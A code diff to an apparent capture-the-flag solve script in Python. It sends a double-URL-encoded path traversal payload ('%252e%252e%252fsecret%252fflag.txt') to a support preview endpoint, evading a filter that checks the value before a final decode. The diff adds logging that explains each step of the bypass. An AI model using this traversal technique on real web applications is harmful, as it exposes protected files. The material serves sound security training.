@@ -1,6 +1,7 @@
 import argparse
 import html
 import re
+from urllib.parse import unquote
 from urllib.parse import parse_qsl, urlparse
 
 import requests
@@ -14,6 +15,14 @@ DEFAULT_GATEWAY = (
 PAYLOAD = "%252e%252e%252fsecret%252fflag.txt"
 
 
+def log_step(number, title):
+    print(f"[STEP {number}] {title}")
+
+
+def log_info(message):
+    print(f"  - {message}")
+
+
 def parse_gateway(gateway):
     parsed = urlparse("http://" + gateway)
     base_url = f"{parsed.scheme}://{parsed.netloc}"
@@ -25,8 +34,7 @@ def parse_gateway(gateway):
 
 def bootstrap_session(session, base_url, token):
     response = session.get(
-        f"{base_url}/",
-        params={"fctftoken": token},
+        f"{base_url}/?fctftoken={token}",
         allow_redirects=False,
         timeout=10,
     )
@@ -62,23 +70,38 @@ def main():
     )
     args = parser.parse_args()
 
+    log_step(1, "Parse gateway and extract token")
     base_url, token = parse_gateway(args.gateway)
+    log_info(f"Base URL: {base_url}")
+    log_info(f"Token length: {len(token)}")
+    log_info(f"Raw payload: {args.payload}")
 
     session = requests.Session()
     session.trust_env = False
 
-    bootstrap_session(session, base_url, token)
+    log_step(2, "Explain the bypass idea")
+    first_decode = unquote(args.payload)
+    second_decode = unquote(first_decode)
+    log_info(f"After first decode:  {first_decode}")
+    log_info(f"After second decode: {second_decode}")
+    log_info("The filter checks the raw value before the final unquote() in app.py")
 
-    response = session.get(
-        f"{base_url}/support/tool",
-        params={"asset": args.payload},
-        timeout=10,
-    )
+    log_step(3, "Bootstrap session through the gateway")
+    bootstrap_session(session, base_url, token)
+    log_info(f"Cookies after bootstrap: {session.cookies.get_dict()}")
+
+    log_step(4, "Send traversal payload to support preview")
+    response = session.get(f"{base_url}/support/tool?asset={args.payload}", timeout=10)
     if not response.ok:
         raise SystemExit(f"Exploit request failed: HTTP {response.status_code}\n{response.text}")
+    log_info(f"HTTP status: {response.status_code}")
+    log_info(f"Final URL: {response.url}")
 
+    log_step(5, "Extract preview body and recover the flag")
     status_code, content = extract_preview_text(response.text)
-    print(f"[+] Preview status: {status_code}")
+    log_info(f"Preview status: {status_code}")
+    print()
+    print("[RESULT] Preview content")
     print(content.strip())
 
 
